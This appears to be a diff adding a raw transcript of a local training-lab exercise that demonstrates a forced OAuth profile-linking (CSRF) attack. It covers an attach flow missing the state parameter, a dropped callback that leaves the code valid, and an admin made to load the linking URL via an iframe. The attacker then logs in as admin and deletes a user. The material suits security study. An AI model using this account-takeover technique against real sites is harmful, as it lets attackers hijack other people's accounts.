@@ -1,0 +1,22 @@
+﻿Forced OAuth profile linking — raw transcript (local lab, verified)
+
+  blog :4200 (blog.lvh.me)  social :4200 (social.lvh.me)
+
+--- STEP 1-2: normal attach flow (no state!) ---
+POST /login (wiener:peter) -> logged in
+GET /attach-social -> 302 social /auth?...redirect_uri=.../oauth-linking (NO state)
+social login peter.wiener:hotdog -> 302 /oauth-linking?code=... -> linked
+
+--- STEP 3: intercept & DROP the /oauth-linking?code=... request ---
+-> code=4259aa121874b998e05f4a093caf646d remains VALID
+
+--- STEP 4: victim (admin, logged in) visits the iframe URL ---
+GET /oauth-linking?code=4259aa121874b998e05f4a093caf646d
+-> 200 (attacker social profile now OWNS the admin account)
+
+--- STEP 5: attacker logs out, 'Log in with social media' ---
+-> 302 social /auth (session) -> code -> /social-callback
+-> 200 Logged in as <b>admin</b>
+
+--- STEP 6 ---
+GET /admin/delete?username=carlos -> 200 Congratulations, you solved the lab!
